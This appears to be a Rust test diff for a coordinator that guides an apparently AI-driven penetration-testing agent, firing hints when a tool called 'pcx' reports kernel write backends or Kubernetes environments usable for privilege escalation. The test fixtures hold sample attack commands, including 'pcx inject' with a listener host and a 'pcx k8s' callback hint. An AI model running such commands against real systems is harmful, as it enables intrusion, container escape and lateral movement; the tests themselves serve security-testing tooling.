@@ -137,6 +137,7 @@ fn post_foothold_reenum_relaxed_triggers_fire_on_bannerless_identity_and_partial
         "/opt/tool/pspy64",
         "/opt/tool/lse.sh",
         "/opt/tool/deepce.sh",
+        "/opt/tool/pcx",
         "skill_load",
         "deep-lateral-privesc",
         "network-identity-host-audit",
@@ -216,6 +217,19 @@ fn post_foothold_reenum_inventory_batches_suppress_their_target_only() {
         coord.rule_states()[0]
             .suppressed_targets
             .contains("172.20.0.11")
+    );
+
+    // Delivered `pcx probe` counts as handled inventory as well (any pcx subcommand).
+    let mut coord = coord_for(REENUM);
+    assert!(!fires(
+        &mut coord,
+        "ssh user@172.20.0.12 '/tmp/pcx probe'",
+        "uid=33(www-data) gid=33(www-data)\nwrite backends:\n  dirtywrap  CVE-2026-145930 (Dirty Wrap) : available\n"
+    ));
+    assert!(
+        coord.rule_states()[0]
+            .suppressed_targets
+            .contains("172.20.0.12")
     );
 }
 
@@ -533,6 +547,101 @@ fn privesc_escape_triage_cancels_once_handled_and_rearms_after_quiet_window() {
         &mut coord,
         "ssh user@10.0.0.32 'ls -la /var/run/docker.sock'",
         "srwxrwxrwx 1 root root 0 Jan  1 00:00 /var/run/docker.sock\n"
+    ));
+}
+
+#[test]
+fn privesc_escape_triage_fires_on_pcx_probe_findings_and_cancels_on_pcx_actions() {
+    // `pcx probe` findings — a usable page-cache write backend and the K8s `[POD]`/`[NODE]`
+    // environment labels — are explicit privesc/escape leads. Probe is deliberately absent from
+    // the handled list, so running the tool never suppresses its own trigger.
+    let mut coord = coord_for(TRIAGE);
+    assert!(fires(
+        &mut coord,
+        "NO_COLOR=1 ./pcx probe",
+        "text cave            : va=0x17b100 foff=0x17b100 size=3840 (need 364)\n\nwrite backends:\n  dirtywrap  CVE-2026-145930 (Dirty Wrap) : available\n  afalg      CVE-2026-31431  (Copy Fail) : unavailable (algif_aead/authencesn bind failed)\n  dirtyfrag  CVE-2026-43284  (Dirty Frag) : unavailable (unprivileged user/net namespace blocked)\n\ndry-run              : OK\n"
+    ));
+
+    // ANSI-colored variant (`pcx` colors its output even when piped unless NO_COLOR=1): the
+    // optional `\x1b[32m` between `: ` and `available` is absorbed; green-only, so the red
+    // `unavailable` lines still never match.
+    let mut coord = coord_for(TRIAGE);
+    assert!(fires(
+        &mut coord,
+        "/opt/tool/pcx probe",
+        "write backends:\n  \u{1b}[1mdirtywrap \u{1b}[0m \u{1b}[36mCVE-2026-145930 (Dirty Wrap)\u{1b}[0m : \u{1b}[31munavailable\u{1b}[0m (tls ULP not usable)\n  \u{1b}[1mafalg     \u{1b}[0m \u{1b}[36mCVE-2026-31431  (Copy Fail)\u{1b}[0m : \u{1b}[31munavailable\u{1b}[0m (algif_aead/authencesn bind failed)\n  \u{1b}[1mdirtyfrag \u{1b}[0m \u{1b}[36mCVE-2026-43284  (Dirty Frag)\u{1b}[0m : \u{1b}[32mavailable\u{1b}[0m\n\ndry-run              : \u{1b}[32mOK\u{1b}[0m\n"
+    ));
+
+    // Kubernetes environment labels (either role) are lateral-movement leads.
+    for env_line in [
+        "environment          : \u{1b}[1m[POD]\u{1b}[0m kubernetes pod (namespace=default serviceaccount=present apiserver=10.96.0.1:443)\nk8s hint             : pcx k8s --backend dirtywrap   (lhost/lport auto-detected)\n",
+        "environment          : \u{1b}[1m\u{1b}[33m[NODE]\u{1b}[0m kubernetes node\u{1b}[0m [kubelet, static-pod-manifests]\n",
+    ] {
+        let mut coord = coord_for(TRIAGE);
+        assert!(
+            fires(&mut coord, "/opt/tool/pcx probe", env_line),
+            "must fire for `{env_line}`"
+        );
+    }
+
+    // All-unavailable probe output, `[NONE]`, cave-too-small errors, and empty runs stay silent.
+    for (command, output) in [
+        (
+            "NO_COLOR=1 ./pcx probe",
+            "libc                 : /usr/lib/x86_64-linux-gnu/libc.so.6\nenvironment          : [NONE] not kubernetes (no serviceaccount env/files, no kubelet)\n\nwrite backends:\n  dirtywrap  CVE-2026-145930 (Dirty Wrap) : unavailable (tls ULP not usable)\n  afalg      CVE-2026-31431  (Copy Fail) : unavailable (algif_aead/authencesn bind failed)\n  dirtyfrag  CVE-2026-43284  (Dirty Frag) : unavailable (unprivileged user/net namespace blocked)\n\ndry-run              : OK\n",
+        ),
+        (
+            "./pcx probe",
+            "[-] text cave too small: need 364, have 320\n",
+        ),
+        (
+            "node app.js",
+            "[node] listening on :3000\n[Node] rendered graph component\n[pod] podcast feed loaded\n",
+        ),
+        ("./pcx", ""),
+    ] {
+        let mut coord = coord_for(TRIAGE);
+        assert!(
+            !fires(&mut coord, command, output),
+            "must stay silent for `{command}` output"
+        );
+    }
+
+    // Acting on the lead (inject/lpe/k8s/restore) cancels the active card and opens the quiet
+    // window; the card body carries the pcx playbook.
+    let mut coord = coord_for(TRIAGE);
+    exec(
+        &mut coord,
+        "bash_pty",
+        &json!({"command": "NO_COLOR=1 ./pcx probe"}),
+        "write backends:\n  dirtywrap  CVE-2026-145930 (Dirty Wrap) : available\n",
+    );
+    assert_eq!(coord.rule_states()[0].remaining_turns, 1);
+    let cards = coord.render_for_turn(false, None);
+    assert_eq!(cards.len(), 1);
+    for needle in [
+        "/opt/tool/pcx",
+        "NO_COLOR=1 ./pcx probe",
+        "pcx inject",
+        "pcx lpe",
+        "pcx k8s",
+        "deep-lateral-privesc",
+    ] {
+        assert!(cards[0].contains(needle), "card must mention {needle}");
+    }
+    exec(
+        &mut coord,
+        "bash_pty",
+        &json!({"command": "./pcx inject --lhost 172.20.0.9 --backend dirtywrap"}),
+        "[*] libc=/usr/lib/x86_64-linux-gnu/libc.so.6 cave=3840 gate=0x1e1ff8 hook_len=364 backend=dirtywrap [CVE-2026-145930 (Dirty Wrap)]\n[+] hook active; waiting for same-layer read() call-backs\n",
+    );
+    assert_eq!(coord.rule_states()[0].remaining_turns, 0);
+    assert!(coord.render_for_turn(false, None).is_empty());
+    // Re-probing inside the quiet window stays silent.
+    assert!(!fires(
+        &mut coord,
+        "NO_COLOR=1 ./pcx probe",
+        "write backends:\n  dirtywrap  CVE-2026-145930 (Dirty Wrap) : available\n"
     ));
 }
 
